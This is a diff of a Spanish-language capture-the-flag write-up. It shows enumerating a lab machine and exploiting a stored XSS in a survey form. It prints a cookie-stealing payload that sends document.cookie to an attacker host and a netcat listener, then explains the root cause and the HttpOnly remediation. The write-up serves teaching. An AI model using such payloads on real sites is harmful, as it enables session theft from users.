@@ -10,14 +10,14 @@ image:
 render_with_liquid: false
 ---
 
-## Enumeracion
+## Enumeración
 Empiezo haciendo un ping para deducir con el TTL que SO usa.
 `ping -c 1 vmip`
 `64 bytes from vmip: icmp_seq=1 ttl=62 time=28.1 ms`
 
-Lo mas probable es que sea linux o mac.
+Lo más probable es que sea linux o mac.
 `http://vmip:5000`
-Sigo con nmap para saber que puertos tiene abiertos.
+Sigo con nmap para saber qué puertos tiene abiertos.
 `nmap -sVC vmip`
 ```
 PORT     STATE SERVICE VERSION
@@ -36,15 +36,15 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
 Veo que tiene un servidor CUPS en el puerto 631 y una web python en el 5000.
-Voy a investigar el servidor web ya que es el mas interesante.
+Voy a investigar el servidor web ya que es el más interesante.
 
-## Analisis puerto 5000
+## Análisis puerto 5000
 
 Empiezo entrando a la web.
 Y veo que tiene una encuesta para encontrar pareja en la que es revisada por humanos.
 Sabiendo eso veo una oportunidad para explotar un XSS.
 
-Hago un `curl` a la parte de la pagina de las encuestas.
+Hago un `curl` a la parte de la página de las encuestas.
 `curl http://vmip:5000/survey`
 ```
 <!DOCTYPE html>
@@ -170,10 +170,10 @@ Hago un `curl` a la parte de la pagina de las encuestas.
 </html> 
 ```
 
-Veo que tiene varios `textarea` e `input` en el que se pueda explotar el XSS escapando del atributo facilmente.
-## Explotacion
+Veo que tiene varios `textarea` e `input` en el que se pueda explotar el XSS escapando del atributo fácilmente.
+## Explotación
 
-Voy a usar un payload que recoja las cookies de la victima y me las pase a mi.
+Voy a usar un payload que recoja las cookies de la víctima y me las pase a mí.
 
 Payload inputs:
 `"><script>fetch('http://TU_IP:PUERTO/?c='+document.cookie)</script>`
@@ -186,7 +186,7 @@ Pongo el listener en el puerto `4444`.
 `nc -nlvp 4444`
 
 Me pongo a rellenar el formulario con todos los payloads que pueda y lo mando.
-### Obtencion de flag
+### Obtención de flag
 Y al mandarlo recibo una respuesta con la flag:
 ```
 connect to [vmip] from (UNKNOWN) [atckip] 50368
@@ -203,7 +203,7 @@ Accept-Language: en-US,en;q=0.9
 
 ```
 
-## Causa raiz
-El XSS se ejecuta ya que en el primer caso escapa del atributo con `">` y en el otro sale del textarea con `</textarea>` y como sale de la etiqueta o del atributo eso es lo que permite que el codigo de JavaScript se ejecute. Esto solo es posible porque la aplicacion no esta escapando el input del usuario antes de insertarlo en el HTML.
-## Remediacion
+## Causa raíz
+El XSS se ejecuta ya que en el primer caso escapa del atributo con `">` y en el otro sale del textarea con `</textarea>` y como sale de la etiqueta o del atributo eso es lo que permite que el código de JavaScript se ejecute. Esto solo es posible porque la aplicación no está escapando el input del usuario antes de insertarlo en el HTML.
+## Remediación
 Esto con la flag `HttpOnly` hubiera reducido las posibilidades ya que impide que las cookies sean modificadas o leidas por un script de JavaScript del navegador.
